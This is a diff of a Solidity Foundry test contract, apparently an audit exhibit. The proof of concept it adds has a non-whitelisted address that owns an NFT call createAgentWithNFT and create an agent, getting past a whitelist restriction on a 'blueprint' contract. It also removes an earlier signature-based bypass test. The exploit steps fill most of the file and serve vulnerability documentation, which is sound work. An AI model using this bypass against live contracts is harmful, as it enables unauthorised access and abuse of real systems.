@@ -2,58 +2,64 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_201_L09_r1 is ExhibitHarness {
-    function _setupPayment(address token, uint256 cost) private {
-        blueprint.addPaymentAddress(token);
-        blueprint.setCreateAgentTokenCost(token, cost);
-    }
-
-    function _fundAndApprove(address signer, address token, uint256 amount) private {
-        mockToken.mint(signer, amount);
-        vm.prank(signer);
-        mockToken.approve(address(blueprint), amount);
-    }
-
-    function _makeSig(uint256 pk, bytes32 pid, string memory base64Proposal, string memory serverURL)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, base64Proposal, serverURL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
-    }
+    MockERC721 private nft;
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_admin_action", 1);
 
-        address token = address(mockToken);
-        _setupPayment(token, 100);
+        address whitelisted = address(0xB0B);
+        address attacker = address(0xA77AC4);
+        uint256 tokenId1 = 1;
+        uint256 tokenId2 = 2;
 
-        uint256 pk = 0xA11CE;
-        address signer = vm.addr(pk);
-        assertFalse(blueprint.isWhitelistUser(signer), "signer is whitelisted");
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
 
-        _fundAndApprove(signer, token, 1000);
+        _createWhitelistedAgent(whitelisted, tokenId1);
 
-        bytes32 pid = bytes32(uint256(0x123456));
-        string memory base64Proposal = "proposal";
-        string memory serverURL = "https://example.com";
-        bytes memory sig = _makeSig(pk, pid, base64Proposal, serverURL);
+        // Owner resets the whitelisted user's creation status and token status.
+        blueprint.resetAgentCreationStatus(whitelisted, tokenId1);
 
+        // Attacker is not whitelisted but owns an NFT.
+        nft.mint(attacker, tokenId2);
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
+
+        bytes32 attackerProjectId = keccak256("attacker-project");
         bytes memory data = abi.encodeWithSelector(
-            blueprint.createAgentWithTokenWithSig.selector,
-            pid,
-            base64Proposal,
+            blueprint.createAgentWithNFT.selector,
+            attackerProjectId,
+            "base64Proposal",
             address(0),
-            serverURL,
-            token,
-            sig
+            "serverURL",
+            tokenId2
         );
 
-        bool ok = _bypass("nonWhitelistedCreatesAgentWithTokenWithSig", address(blueprint), data);
+        vm.startPrank(attacker);
+        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
+        vm.stopPrank();
+
         assertTrue(ok, "bypass failed");
-        assertEq(blueprint.getLatestUserProjectID(signer), pid, "agent not created for signer");
+        assertTrue(
+            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
+            "attacker agent was not created"
+        );
+    }
+
+    function _createWhitelistedAgent(address whitelisted, uint256 tokenId) private {
+        blueprint.addWhitelistAddress(whitelisted);
+        nft.mint(whitelisted, tokenId);
+
+        vm.prank(whitelisted);
+        blueprint.createAgentWithWhitelistUsers(
+            projectId,
+            "base64Proposal",
+            address(0),
+            "serverURL",
+            tokenId
+        );
     }
 }
